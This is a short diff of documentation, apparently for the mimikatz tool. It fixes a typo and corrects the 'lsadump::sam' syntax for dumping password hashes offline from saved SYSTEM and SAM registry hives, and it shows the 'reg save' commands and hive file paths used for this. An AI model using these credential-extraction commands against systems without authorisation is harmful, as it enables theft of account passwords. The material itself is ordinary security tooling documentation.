@@ -59,14 +59,15 @@ You can backup `SYSTEM` & `SAM` hives with:
 reg save HKLM\SYSTEM SystemBkup.hiv
 reg save HKLM\SAM SamBkup.hiv
 ```
-Or use Volue Shadow Copy / BootCD to backup these files:
+Or use Volume Shadow Copy / BootCD to backup these files:
 ```
 C:\Windows\System32\config\SYSTEM
 C:\Windows\System32\config\SAM
 ```
+_Of course, you can also use files directly from another Windows location._  
 Then
 ```
-mimikatz # lsadump::sam SystemBkup.hiv SamBkup.hiv
+mimikatz # lsadump::sam /system:SystemBkup.hiv /sam:SamBkup.hiv
 Domain : VM-W7-ULT-X
 SysKey : 74c159e4408119a0ba39a7872e9d9a56
 
